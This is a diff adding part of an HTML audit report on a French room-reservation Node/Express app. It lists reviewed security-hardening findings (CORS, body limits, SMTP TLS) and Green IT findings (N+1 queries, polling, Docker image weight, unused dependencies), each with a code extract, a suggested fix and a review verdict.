+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The Express app at line 19 has no helmet or equivalent middleware, and package.json does not list helmet. Security headers are absent and X-Powered-By is left at its default, which is a minor hardening gap.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-40" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-40</span> <span class="badge minor">Minor</span> <code>src/server.js:21</code></p>
+<h3>CORS allows every origin with credentials</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A05:2021 – Security Misconfiguration; OWASP A01:2021 – Broken Access Control</dd>
+<dt>Finding</dt><dd><p>Any website is allowed to call the API cross-origin, and credentials are declared as allowed. Browsers refuse a wildcard origin with credentials, so the intent is not met in practice, but the configuration exposes the API to any origin that a later change could pair with credentialed requests (the prefs cookie is sent with every request).</p></dd>
+<dt>Extract</dt><dd><pre><code>app.use(cors({ origin: &quot;*&quot;, credentials: true }));</code></pre></dd>
+<dt>Fix</dt><dd><p>List the trusted front-end origins explicitly, and only enable credentials for them:<br>app.use(cors({ origin: [&quot;https://reservsalles.villebrune.example&quot;], credentials: true }));</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span> Severity revised from major to minor.</p><p>Line 21 sets origin &quot;*&quot; with credentials true, which is a misconfiguration. The finding itself admits that browsers reject a wildcard origin with credentials, so the practical impact is low and the severity is downgraded from major to minor.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-41" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-41</span> <span class="badge minor">Minor</span> <code>src/server.js:23</code></p>
+<h3>JSON and form bodies accepted up to 50 MB</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A04:2021 – Insecure Design (resource exhaustion); CWE-400</dd>
+<dt>Finding</dt><dd><p>The public API parses request bodies of up to 50 MB for JSON and for urlencoded data (also on line 24). A few concurrent requests are enough to exhaust the memory of the single Node process. None of the routes needs more than a few kilobytes.</p></dd>
+<dt>Extract</dt><dd><pre><code>app.use(bodyParser.json({ limit: &quot;50mb&quot; }));</code></pre></dd>
+<dt>Fix</dt><dd><p>Reduce the limit to what the forms need, for example &quot;100kb&quot;, on both body parsers:<br>app.use(bodyParser.json({ limit: &quot;100kb&quot; }));<br>app.use(bodyParser.urlencoded({ extended: true, limit: &quot;100kb&quot; }));</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 23 sets bodyParser.json limit to 50mb, and line 24 does the same for urlencoded bodies, on a public API with no rate limiting. This is a real resource-exhaustion exposure, but it needs concurrent requests, so the minor severity is kept.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-42" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-42</span> <span class="badge minor">Minor</span> <code>src/utils/mail.js:7</code></p>
+<h3>SMTP connection does not require TLS</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A02:2021 – Cryptographic Failures (TLS enforcement); OWASP Transport Layer Security Cheat Sheet</dd>
+<dt>Finding</dt><dd><p>Port 587 uses opportunistic STARTTLS: if an attacker strips the STARTTLS offer, nodemailer falls back to plaintext and sends SMTP_USER and SMTP_PASSWORD in clear. Nothing in the transport forces encryption.</p></dd>
+<dt>Extract</dt><dd><pre><code>port: 587,</code></pre></dd>
+<dt>Fix</dt><dd><p>Force the upgrade and certificate validation:<br>port: 587, secure: false, requireTLS: true, tls: { rejectUnauthorized: true },</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The transport on lines 5-12 sets port 587 with no secure or requireTLS option, so it relies on opportunistic STARTTLS as the finding states. This is a deviation from good practice with a conditional (active downgrade) risk, so minor severity is appropriate.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article></section>
+<section data-axis="green-it"><h2 id="axis-green-it">Green IT <span class="section-count">— 19 findings</span></h2>
+<article class="finding card" id="GREEN-01" data-axis="green-it" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-01</span> <span class="badge major">Major</span> <code>src/jobs/rappels.js:7</code></p>
+<h3>Reminder job loads the whole reservations table on every run</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (back-end: ne charger que les données utiles, filtrer en SQL); RGESN (Back-end: traitements inutiles)</dd>
+<dt>Finding</dt><dd><p>The query has no WHERE clause, so every run loads all reservations ever made, including past ones and those whose reminder has already been sent (rappel_envoye = 1). The filtering on the 24-hour window and on the flag is then done in JavaScript, so the work grows with the history.</p></dd>
+<dt>Extract</dt><dd><pre><code>db.all(&quot;SELECT * FROM reservations&quot;, function (err, resas) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Filter in SQL so that only the reservations to remind are loaded:<br>db.all(&quot;SELECT r.*, u.email FROM reservations r JOIN utilisateurs u ON u.id = r.utilisateur_id WHERE r.rappel_envoye = 0 AND r.debut &gt; ? AND r.debut &lt;= ?&quot;, [maintenant, dans24h], function (err, resas) { ... });</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 7 is <code>db.all(&quot;SELECT * FROM reservations&quot;, ...)</code> with no WHERE clause, and the 24-hour window and rappel_envoye filtering happen afterwards in JavaScript (lines 12-13). Every run therefore loads the full history, which is distinct from the frequency issue in GREEN-03.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-02" data-axis="green-it" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-02</span> <span class="badge major">Major</span> <code>src/jobs/rappels.js:10</code></p>
+<h3>N+1 queries and per-row writes in the reminder job</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (back-end: pas de requête dans une boucle, jointure SQL); RGESN (Back-end: requêtes)</dd>
+<dt>Finding</dt><dd><p>For each reservation in the table, a separate SELECT on utilisateurs is issued inside forEach, and an UPDATE is issued per reminder (line 15). With N reservations, the job runs N+1 queries every 10 seconds. A single JOIN would do the same work in one query.</p></dd>
+<dt>Extract</dt><dd><pre><code>db.get(&quot;SELECT * FROM utilisateurs WHERE id = ?&quot;, [resa.utilisateur_id], function (err2, utilisateur) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Join the user in the initial query (see the previous finding) and update the sent reminders in one statement, for example: UPDATE reservations SET rappel_envoye = 1 WHERE id IN (...)</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Inside the forEach at line 9, line 10 issues a separate <code>SELECT * FROM utilisateurs WHERE id = ?</code> per reservation, and line 15 issues an UPDATE per reminder sent. This is an N+1 pattern that a JOIN would avoid, and it runs on the 10-second schedule.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-03" data-axis="green-it" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-03</span> <span class="badge major">Major</span> <code>src/jobs/rappels.js:23</code></p>
+<h3>Reminder job polls every 10 seconds</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (back-end: tâches planifiées à fréquence adaptée); RGESN (Back-end: traitements inutiles)</dd>
+<dt>Finding</dt><dd><p>A full scan of the reservations table, plus one user query per row, runs every 10 seconds, around the clock, even though a reminder only needs to be sent once in the 24 hours before a booking. Most of that work produces nothing.</p></dd>
+<dt>Extract</dt><dd><pre><code>setInterval(verifier, 10 * 1000);</code></pre></dd>
+<dt>Fix</dt><dd><p>Run the job once a few minutes or hours apart, and only select the reservations that actually need a reminder:<br>setInterval(verifier, 15 * 60 * 1000);</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The line reads <code>setInterval(verifier, 10 * 1000)</code> and demarrer() is called unconditionally from src/server.js:48, so the full verification runs every 10 seconds. A reminder only matters in a 24-hour window, so most runs produce no output.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-04" data-axis="green-it" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-04</span> <span class="badge major">Major</span> <code>src/routes/export.js:16</code></p>
+<h3>Archive export loads the whole reservations table into memory</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (back-end: pagination/traitement par lots des gros volumes); RGESN (Back-end: traitements)</dd>
+<dt>Finding</dt><dd><p>The export reads every reservation ever made into one array and then builds the whole CSV as a single string in memory. Memory use and response time grow with the full history on each call, and the request can exhaust the process on a large table.</p></dd>
+<dt>Extract</dt><dd><pre><code>db.all(&quot;SELECT * FROM reservations&quot;, function (err, lignes) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Stream the rows instead of buffering them: use db.each() or a cursor and write each line to a fs.createWriteStream, optionally filtering by period (WHERE debut BETWEEN ? AND ?).</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>SELECT * FROM reservations loads every row into the lignes array (line 16) and the whole CSV is built in memory before writing. This is an admin-triggered, on-demand endpoint, so the impact is significant on large tables but not a recurring waste, which keeps it at major.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-05" data-axis="green-it" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-05</span> <span class="badge major">Major</span> <code>src/routes/export.js:33</code></p>
+<h3>Export download reads the whole file synchronously into memory</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (back-end: pas de lecture synchrone bloquante; streaming des fichiers); RGESN (Back-end: traitements)</dd>
+<dt>Finding</dt><dd><p>readFileSync loads the entire export into memory and blocks the Node event loop until it is read, so one large download stalls every concurrent request. The file is then copied again by res.send.</p></dd>
+<dt>Extract</dt><dd><pre><code>const contenu = fs.readFileSync(fichier);</code></pre></dd>
+<dt>Fix</dt><dd><p>Stream the file instead of buffering it:<br>router.get(&quot;/fichier&quot;, function (req, res, next) {<br>  res.download(path.join(DOSSIER, path.basename(req.query.nom)), next);<br>});</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>fs.readFileSync (line 33) loads the entire export into memory and blocks the event loop during the read, as described. The claim that res.send copies the buffer again is imprecise, but the blocking, large-file problem is real, so major is kept.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-06" data-axis="green-it" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-06</span> <span class="badge major">Major</span> <code>src/routes/salles.js:14</code></p>
+<h3>N+1 queries and unbounded load in GET /api/salles</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (back-end: requêtes groupées, pagination, pas de requête dans une boucle); RGESN (Back-end: traitements et requêtes)</dd>
+<dt>Finding</dt><dd><p>The handler runs one query per room inside forEach (N+1), and each query is a full scan of reservations because salle_id is not indexed. Every request returns the entire reservation history of every room with no limit or date filter (past bookings included), so the cost grows with both the number of rooms and the history size.</p></dd>
+<dt>Extract</dt><dd><pre><code>db.all(&quot;SELECT * FROM reservations WHERE salle_id = &quot; + salle.id, function (err2, resas) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Fetch the data in one query and group it in memory, with a limit on the period returned:<br>db.all(&quot;SELECT * FROM reservations WHERE debut &gt;= ? ORDER BY debut LIMIT ?&quot;, [debutPeriode, limite], function (err, resas) { /* group by salle_id in JS */ });</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Lines 13-14 issue one db.all query per salle inside forEach, which is an N+1 pattern. The schema in db.js defines no index on reservations.salle_id (no CREATE INDEX anywhere in the repo), and the query has no LIMIT or date filter, so the full history is loaded each time. The impact grows with rooms and history size, which fits major rather than critical.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-07" data-axis="green-it" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-07</span> <span class="badge major">Major</span> <code>src/server.js:19</code></p>
+<h3>No response compression middleware on the API</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>RGESN (Hébergement: compression des réponses gzip/brotli); CNUMR BP (compression HTTP)</dd>
+<dt>Finding</dt><dd><p>No compression middleware is registered, so the JSON responses, including the room list with all reservations (src/routes/salles.js), and the CSV exports go out uncompressed. Text JSON typically compresses by a large factor, so every API call transfers more data than needed.</p></dd>
+<dt>Extract</dt><dd><pre><code>const app = express();</code></pre></dd>
+<dt>Fix</dt><dd><p>Add the compression middleware before the routes (npm install compression):<br>const compression = require(&quot;compression&quot;);<br>app.use(compression());</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>No compression middleware is registered in src/server.js, and a repository-wide search finds no gzip, compression or proxy configuration. The salles route returns the full room list with all reservations uncompressed, so the major severity is kept.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-08" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-08</span> <span class="badge minor">Minor</span> <code>.gitignore:2</code></p>
+<h3>Generated export files not excluded from version control</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (développement: ne pas versionner les fichiers générés)</dd>
+<dt>Finding</dt><dd><p>Only node_modules/ and data/ are ignored. The CSV and ZIP files generated into exports/ (which contain reservation data) can therefore be committed by mistake, adding binary weight to the repository and leaking personal data.</p></dd>
+<dt>Extract</dt><dd><pre><code>data/</code></pre></dd>
+<dt>Fix</dt><dd><p>Add the generated export files to .gitignore while keeping the placeholder:<br>exports/*<br>!exports/.gitkeep</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>.gitignore only contains node_modules/ and data/, while src/routes/export.js writes CSV and ZIP files into exports/ (only exports/.gitkeep exists in the repository), so generated reservation exports are not ignored and could be committed by mistake. The finding is a minor hygiene deviation; its Green IT framing is loose, and the personal-data aspect is secondary to the versioning concern.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-09" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-09</span> <span class="badge minor">Minor</span> Repository as a whole</p>
+<h3>No lockfile: dependency tree not reproducible and not cacheable</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (dépendances: installations reproductibles et mises en cache)</dd>
+<dt>Finding</dt><dd><p>The repository has no package-lock.json. Each &quot;npm install&quot; in the Dockerfile re-resolves the semver ranges, so the installed tree changes over time, and CI or Docker layers cannot reuse a stable dependency cache.</p></dd>
+
+<dt>Fix</dt><dd><p>Generate and commit the lockfile (npm install --package-lock-only), then use &quot;npm ci --omit=dev&quot; in the Dockerfile and CI so that the install is reproducible and cacheable.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>No lockfile exists in the repository and the Dockerfile runs <code>npm install</code> (line 5), so the installed tree is re-resolved at each build. The impact is limited to reproducibility and caching of the dependency layer, which is a minor Green IT deviation; the cache claim is somewhat overstated since <code>COPY . .</code> precedes the install and already invalidates it on any source change.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-10" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-10</span> <span class="badge minor">Minor</span> <code>Dockerfile:1</code></p>
+<h3>Unpinned full base image node:latest, single stage</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>RGESN (Hébergement: poids et sobriété des images/déploiement); CNUMR BP (build et conteneurs)</dd>
+<dt>Finding</dt><dd><p>The image is built from the full, unpinned node:latest image (a Debian-based image of several hundred MB) with a single stage, so the build toolchain and every dependency end up in the runtime image. Each rebuild may also pull a different base, which makes the image heavier and non-reproducible.</p></dd>
+<dt>Extract</dt><dd><pre><code>FROM node:latest</code></pre></dd>
+<dt>Fix</dt><dd><p>Pin a slim base and use a multi-stage build so that only production files reach the final image:<br>FROM node:20-alpine AS build<br>WORKDIR /app<br>COPY package*.json ./<br>RUN npm ci --omit=dev<br>COPY src ./src<br>FROM node:20-alpine<br>WORKDIR /app<br>COPY --from=build /app /app<br>CMD [&quot;node&quot;, &quot;src/server.js&quot;]</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span> Severity revised from major to minor.</p><p>The Dockerfile is single-stage on <code>FROM node:latest</code>, so build tooling (needed for compiling sqlite3 4.0.6) stays in the runtime image, which is a real weight issue. The impact is a one-time image size and pull cost per deployment rather than systematic waste, so major is downgraded to minor.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-11" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-11</span> <span class="badge minor">Minor</span> <code>Dockerfile:4</code></p>
+<h3>COPY . . before npm install: cache invalidated and host artefacts copied into the image</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (build et conteneurs: cache de couches, images légères)</dd>
+<dt>Finding</dt><dd><p>Copying the whole context before &quot;npm install&quot; means any source edit invalidates the dependency layer, so every build reinstalls all packages. With no .dockerignore, host node_modules/, the local data/ SQLite database and .git are also copied into the image, adding weight.</p></dd>
+<dt>Extract</dt><dd><pre><code>COPY . .</code></pre></dd>
+<dt>Fix</dt><dd><p>Copy the manifests first and exclude host artefacts with a .dockerignore (node_modules, data, exports, .git, .env):<br>COPY package*.json ./<br>RUN npm ci --omit=dev<br>COPY src ./src</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 4 <code>COPY . .</code> comes before <code>RUN npm install</code> at line 5 with no .dockerignore, so any source edit invalidates the dependency layer. The claim about host node_modules/ and data/ being copied is speculative here since neither exists in the repository snapshot, but the cache-invalidation point stands.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-12" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-12</span> <span class="badge minor">Minor</span> <code>Dockerfile:8</code></p>
+<h3>Production container runs nodemon (file watcher) instead of node</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (build et conteneurs: pas d&#39;outil de développement en production)</dd>
+<dt>Finding</dt><dd><p>The image starts the &quot;dev&quot; script, which runs nodemon: a file-watching development tool that stays resident and keeps the process busy, and that also needs the nodemon dependency installed in the image. The production image should only run node. The RUN npm install line also installs every dependency, including the dev tooling.</p></dd>
+<dt>Extract</dt><dd><pre><code>CMD [&quot;npm&quot;, &quot;run&quot;, &quot;dev&quot;]</code></pre></dd>
+<dt>Fix</dt><dd><p>Run node directly and install production dependencies only:<br>RUN npm ci --omit=dev<br>CMD [&quot;node&quot;, &quot;src/server.js&quot;]</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 8 starts the &quot;dev&quot; script, which is <code>nodemon src/server.js</code> per package.json, and nodemon is a runtime dependency installed by <code>RUN npm install</code>. This is a resource-use concern distinct from SEC-33&#39;s privilege concern, so it is not a duplicate; minor is appropriate.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-13" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-13</span> <span class="badge minor">Minor</span> <code>package.json:17</code></p>
+<h3>lodash (full library) used for a single function call</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (dépendances: éviter les bibliothèques lourdes pour une seule fonction)</dd>
+<dt>Finding</dt><dd><p>lodash 4.17.11 is installed in full only for _.sortBy in src/routes/salles.js (line 17). The package is large and the version has critical advisories. A native sort does the same job without a dependency.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;lodash&quot;: &quot;4.17.11&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>In src/routes/salles.js replace the lodash call with a native sort, then remove lodash from package.json:<br>res.json(salles.slice().sort((a, b) =&gt; a.nom.localeCompare(b.nom)));</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>src/routes/salles.js line 2 requires the full lodash and line 17 uses only _.sortBy(salles, &quot;nom&quot;), which a native sort could replace. The impact is a one-time install and bundle cost, so minor is correct.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-14" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-14</span> <span class="badge minor">Minor</span> <code>package.json:22</code></p>
+<h3>Development tool nodemon declared as a production dependency</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (dépendances: ne pas embarquer les outils de développement en production)</dd>
+<dt>Finding</dt><dd><p>nodemon is listed under &quot;dependencies&quot; rather than &quot;devDependencies&quot;, so every production install pulls in nodemon and its transitive packages (update-notifier, got, and others, several flagged by npm audit). It is only used by the &quot;dev&quot; script.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;nodemon&quot;: &quot;2.0.2&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Move it to devDependencies:<br>&quot;devDependencies&quot;: { &quot;nodemon&quot;: &quot;2.0.22&quot; }<br>and install with &quot;npm ci --omit=dev&quot; in production.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>nodemon is in &quot;dependencies&quot; at line 22 and is referenced only by the &quot;dev&quot; script at line 8, so it is a development tool installed in production. The Green IT impact is a one-off install overhead with no per-visit cost, so minor is correct.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-15" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-15</span> <span class="badge minor">Minor</span> <code>package.json:23</code></p>
+<h3>Declared dependency &quot;request&quot; is never imported</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (dépendances: supprimer les dépendances inutiles)</dd>
+<dt>Finding</dt><dd><p>A search for require() across src/ finds no use of &quot;request&quot; (deprecated since 2020). It is dead weight that adds a large transitive tree to every install and image, and it carries critical advisories (SSRF, via form-data, tough-cookie, and others) according to npm audit.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;request&quot;: &quot;2.88.0&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Remove the line from package.json (and then regenerate the lockfile):<br>    &quot;request&quot;: &quot;2.88.0&quot;,   ← delete</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span> Severity revised from major to minor.</p><p>A search for require() across the JavaScript files finds no use of &quot;request&quot;, so the dependency declared at line 23 is dead. Its cost is a one-time install and image size overhead rather than a recurring per-visit waste, so the rating is lowered from major to minor.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-16" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-16</span> <span class="badge minor">Minor</span> <code>src/db.js:27</code></p>
+<h3>Missing index on reservations.salle_id (and debut)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (back-end: index sur les colonnes filtrées)</dd>
+<dt>Finding</dt><dd><p>reservations.salle_id is filtered on for every room in the listing (src/routes/salles.js line 14), and debut is filtered on every 10 seconds by the reminder job, but the table has no index on either column. Every filter is a full table scan.</p></dd>
+<dt>Extract</dt><dd><pre><code>db.run(`CREATE TABLE IF NOT EXISTS reservations (</code></pre></dd>
+<dt>Fix</dt><dd><p>Add after the table creation in initialiser():<br>db.run(&quot;CREATE INDEX IF NOT EXISTS idx_reservations_salle ON reservations(salle_id)&quot;);<br>db.run(&quot;CREATE INDEX IF NOT EXISTS idx_reservations_debut ON reservations(debut)&quot;);</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The table has no index on salle_id (src/db.js lines 27-37, no CREATE INDEX anywhere), and src/routes/salles.js line 14 runs one &quot;WHERE salle_id = ...&quot; query per room, so the claim about salle_id holds. The claim about debut is inaccurate: src/jobs/rappels.js line 7 runs &quot;SELECT * FROM reservations&quot; with no WHERE clause and filters debut in JavaScript, so an index on debut would not be used by that job.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-17" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-17</span> <span class="badge minor">Minor</span> <code>src/routes/export.js:21</code></p>
+<h3>CSV built by repeated string concatenation</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (code: structures de données et concaténation efficaces)</dd>
+<dt>Finding</dt><dd><p>Each row rebuilds the growing CSV string with &quot;csv = csv + ...&quot;, which creates a long chain of intermediate strings and costs CPU and memory as the table grows. Collecting the lines in an array and joining once is the expected pattern.</p></dd>
+<dt>Extract</dt><dd><pre><code>csv = csv + [l.id, l.salle_id, l.utilisateur_id, l.debut, l.fin, l.motif, l.statut, l.tarif].join(&quot;;&quot;) + &quot;\n&quot;;</code></pre></dd>
+<dt>Fix</dt><dd><p>const lignesCsv = [&quot;id;salle;utilisateur;debut;fin;motif;statut;tarif&quot;];<br>for (const l of lignes) lignesCsv.push([l.id, l.salle_id, l.utilisateur_id, l.debut, l.fin, l.motif, l.statut, l.tarif].join(&quot;;&quot;));<br>const csv = lignesCsv.join(&quot;\n&quot;) + &quot;\n&quot;;</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 21 does use csv = csv + ... inside the loop, a deviation from the array-and-join pattern. Modern JS engines handle this with rope strings, so the cost is low and the finding is correctly minor.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-18" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-18</span> <span class="badge minor">Minor</span> <code>src/routes/export.js:23</code></p>
+<h3>Generated exports accumulate indefinitely and are written synchronously</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>RGESN (données: limiter la conservation des données); CNUMR BP (stockage et durée de conservation)</dd>
+<dt>Finding</dt><dd><p>Each call writes a new CSV and a ZIP into exports/ and nothing ever removes them, so the directory grows without limit and keeps copies of reservation data (users, motifs). The write is also synchronous and blocks the event loop for every other request while it runs.</p></dd>
+<dt>Extract</dt><dd><pre><code>fs.writeFileSync(path.join(DOSSIER, nom + &quot;.csv&quot;), csv);</code></pre></dd>
+<dt>Fix</dt><dd><p>Write asynchronously and delete the intermediate CSV and old archives, for example after the zip step: await fs.promises.writeFile(...), then fs.promises.unlink(csvPath), plus a scheduled purge of files older than a set retention period.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span> Severity revised from major to minor.</p><p>Nothing in export.js deletes generated CSV or ZIP files, so files accumulate. However the claim that each call writes a new file is overstated: the default nom &quot;reservations&quot; overwrites the same file, so growth happens only with distinct nom values. The synchronous write is a small blocking cost, so the severity is reduced to minor.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="GREEN-19" data-axis="green-it" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">GREEN-19</span> <span class="badge minor">Minor</span> <code>src/utils/mail.js:26</code></p>
+<h3>Confirmation e-mail template read from disk on every send</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>CNUMR BP (back-end: pas de lecture synchrone répétée; mise en cache des ressources); RGESN (Back-end: traitements)</dd>
+<dt>Finding</dt><dd><p>The HTML template is re-read synchronously from disk for every confirmation e-mail, although its content never changes. This is repeated I/O on each reservation request.</p></dd>
+<dt>Extract</dt><dd><pre><code>const modele = fs.readFileSync(path.join(__dirname, &quot;../templates/confirmation.html&quot;), &quot;utf8&quot;);</code></pre></dd>
+<dt>Fix</dt><dd><p>Read the template once at module load and reuse it:<br>const modele = fs.readFileSync(path.join(__dirname, &quot;../templates/confirmation.html&quot;), &quot;utf8&quot;);<br>(then in confirmation(): const html = modele.replace(/{{numero}}/g, idReservation);)</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 26 calls fs.readFileSync on the confirmation template on every call, and confirmation() is invoked on each reservation POST (reservations.js line 30). The template is only 1.1 kB, so the waste is small and minor severity is correct.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article></section>
+<h2>Findings rejected by the verification</h2>
+<p>These findings were proposed by an axis agent then rejected by the review. They are listed for transparency: they do not count in the summary.</p>
+<div class="table-card card"><table>
+<thead><tr><th scope="col">Id</th><th scope="col">Axis</th><th scope="col">Proposed finding</th><th scope="col">Location</th><th scope="col">Reason for rejection</th></tr></thead>
